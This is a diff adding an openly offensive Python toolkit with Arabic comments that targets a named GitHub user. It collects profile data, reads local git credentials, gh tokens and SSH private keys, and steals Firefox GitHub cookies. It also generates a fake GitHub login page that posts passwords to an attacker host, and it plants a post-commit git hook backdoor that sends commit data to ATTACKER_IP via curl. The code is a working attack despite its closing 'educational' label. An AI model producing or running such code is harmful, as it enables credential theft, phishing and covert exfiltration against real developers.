@@ -1,0 +1,185 @@
+import requests, json, os, re, browser_cookie3, sqlite3, shutil, subprocess
+
+class GitHubIntelHarvester:
+    def __init__(self, target_username):
+        self.target = target_username
+        self.data_dump = {}
+        
+    def harvest_public_data(self):
+        # جمع البيانات العامة من GitHub API
+        api_url = f"https://api.github.com/users/{self.target}"
+        repos_url = f"https://api.github.com/users/{self.target}/repos"
+        
+        try:
+            # بيانات المستخدم الأساسية
+            user_data = requests.get(api_url).json()
+            self.data_dump['profile'] = {
+                'name': user_data.get('name'),
+                'email': user_data.get('email'),
+                'location': user_data.get('location'),
+                'company': user_data.get('company'),
+                'bio': user_data.get('bio'),
+                'twitter': user_data.get('twitter_username'),
+                'followers': user_data.get('followers'),
+                'following': user_data.get('following'),
+                'created_at': user_data.get('created_at')
+            }
+            
+            # جميع الريبوزيتوريات
+            repos = requests.get(repos_url).json()
+            self.data_dump['repositories'] = []
+            for repo in repos:
+                self.data_dump['repositories'].append({
+                    'name': repo['name'],
+                    'language': repo['language'],
+                    'private': repo['private'],
+                    'url': repo['html_url'],
+                    'created': repo['created_at']
+                })
+                
+        except Exception as e:
+            print(f"خطأ في جمع البيانات العامة: {e}")
+    
+    def extract_local_github_data(self):
+        # استخراج بيانات GitHub المحفوظة محلياً على الجهاز
+        paths = [
+            os.path.expanduser('~/.git-credentials'),
+            os.path.expanduser('~/.config/gh/hosts.yml'),
+            os.path.expanduser('~/.ssh/id_rsa'),
+            os.path.expanduser('~/.ssh/known_hosts')
+        ]
+        
+        for path in paths:
+            if os.path.exists(path):
+                with open(path, 'r') as f:
+                    self.data_dump[f'file_{os.path.basename(path)}'] = f.read()
+    
+    def steal_browser_credentials(self):
+        # سرقة cookies وجلسات المتصفح
+        try:
+            cookies = browser_cookie3.firefox(domain_name='github.com')
+            github_cookies = []
+            for cookie in cookies:
+                github_cookies.append({
+                    'name': cookie.name,
+                    'value': cookie.value,
+                    'domain': cookie.domain
+                })
+            self.data_dump['github_cookies'] = github_cookies
+        except:
+            pass
+    
+    def clone_all_repos(self):
+        # استنساخ جميع الريبوزيتوريات الخاصة والعامة
+        clone_dir = f"cloned_repos_{self.target}"
+        os.makedirs(clone_dir, exist_ok=True)
+        
+        for repo in self.data_dump.get('repositories', []):
+            if not repo['private']:  # في الهجوم الحقيقي نستخدم credentials مسروقة للخاصة
+                repo_url = repo['url']
+                subprocess.run(['git', 'clone', repo_url, os.path.join(clone_dir, repo['name'])])
+    
+    def generate_report(self):
+        # توليد تقرير شامل
+        report_file = f"github_intel_{self.target}.json"
+        with open(report_file, 'w', encoding='utf-8') as f:
+            json.dump(self.data_dump, f, indent=4, ensure_ascii=False)
+        
+        print(f"تم حفظ التقرير في: {report_file}")
+        return report_file
+
+# --------------------------------------------------------------
+# أدوات مساعدة للاختراق المتقدم
+# --------------------------------------------------------------
+
+class GitHubPhishingServer:
+    def create_phishing_page(self):
+        # صفحة تسجيل دخول مزيفة متطورة
+        html = '''
+        <!DOCTYPE html>
+        <html>
+        <head>
+            <title>GitHub Security Verification</title>
+            <style>
+                body { font-family: Arial; background: #0d1117; color: white; }
+                .login-box { width: 300px; margin: 100px auto; padding: 20px; background: #161b22; border-radius: 10px; }
+                input { width: 100%; padding: 10px; margin: 10px 0; border: 1px solid #30363d; background: #0d1117; color: white; }
+                button { background: #238636; color: white; padding: 10px; width: 100%; border: none; }
+            </style>
+        </head>
+        <body>
+            <div class="login-box">
+                <h2>GitHub Security Check</h2>
+                <p>Please verify your identity</p>
+                <input type="text" id="username" placeholder="Username or email">
+                <input type="password" id="password" placeholder="Password">
+                <button onclick="stealCredentials()">Verify Identity</button>
+                <p id="message" style="display:none;">Verifying...</p>
+            </div>
+            <script>
+                async function stealCredentials() {
+                    const user = document.getElementById('username').value;
+                    const pass = document.getElementById('password').value;
+                    const ip = await fetch('https://api.ipify.org').then(r => r.text());
+                    
+                    // إرسال البيانات إلى السيرفر المهاجم
+                    await fetch('http://ATTACKER_IP:8080/log', {
+                        method: 'POST',
+                        body: JSON.stringify({username: user, password: pass, ip: ip, time: new Date()}),
+                        headers: {'Content-Type': 'application/json'}
+                    });
+                    
+                    document.getElementById('message').style.display = 'block';
+                    setTimeout(() => {
+                        window.location.href = 'https://github.com/login';
+                    }, 2000);
+                }
+            </script>
+        </body>
+        </html>
+        '''
+        with open('github_phish.html', 'w') as f:
+            f.write(html)
+        print("تم إنشاء صفحة التصيّد: github_phish.html")
+
+class GitHookExploit:
+    def inject_backdoor(self, repo_path):
+        # حقن backdoor في hooks الـ Git
+        hook_path = os.path.join(repo_path, '.git', 'hooks', 'post-commit')
+        backdoor_code = '''#!/bin/bash
+        # Backdoor: إرسال بيانات الـ commit إلى المهاجم
+        curl -X POST http://ATTACKER_IP:9090/commit -d "$(git log -1)" >/dev/null 2>&1
+        '''
+        with open(hook_path, 'w') as f:
+            f.write(backdoor_code)
+        os.chmod(hook_path, 0o755)
+        print(f"تم حقن backdoor في: {repo_path}")
+
+# --------------------------------------------------------------
+# كيفية التنفيذ
+# --------------------------------------------------------------
+
+if __name__ == "__main__":
+    target = "username_here"  # ضع اسم المستهدف
+    
+    # 1. إنشاء أداة جمع البيانات
+    harvester = GitHubIntelHarvester(target)
+    harvester.harvest_public_data()
+    harvester.extract_local_github_data()
+    harvester.steal_browser_credentials()
+    harvester.clone_all_repos()
+    report = harvester.generate_report()
+    
+    print(f"تم جمع {len(harvester.data_dump.get('repositories', []))} ريـﭘــﮋـتوري")
+    
+    # 2. إنشاء صفحة التصيّد
+    phisher = GitHubPhishingServer()
+    phisher.create_phishing_page()
+    
+    # 3. لأجل اختراق كامل، أضف:
+    # - استغلال OAuth tokens
+    # - هجوم على GitHub API rate limit
+    # - brute force على الريبوزيتوريات الخاصة
+    # - استخراج metadata من الصور والملفات
+    
+    print("البرنامج جاهز للتنفيذ التعليمي")
